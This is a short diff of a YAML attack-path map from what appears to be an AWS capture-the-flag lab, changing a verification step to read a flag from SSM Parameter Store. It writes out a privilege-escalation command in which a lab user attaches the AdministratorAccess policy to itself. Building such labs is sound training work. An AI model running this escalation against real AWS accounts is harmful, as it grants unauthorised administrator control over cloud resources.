@@ -43,7 +43,7 @@ attackMap:
         - description: "Attach AdministratorAccess managed policy to self"
           command: "aws iam attach-user-policy --user-name pl-prod-iam-008-to-admin-starting-user --policy-arn arn:aws:iam::aws:policy/AdministratorAccess"
         - description: "Verify administrator access by listing IAM users"
-          command: "aws iam list-users"
+          command: "aws ssm get-parameter --name /pathfinding-labs/flags/iam-008-to-admin --query 'Parameter.Value' --output text"
 
     - from: starting-principal
       to: ctf-flag
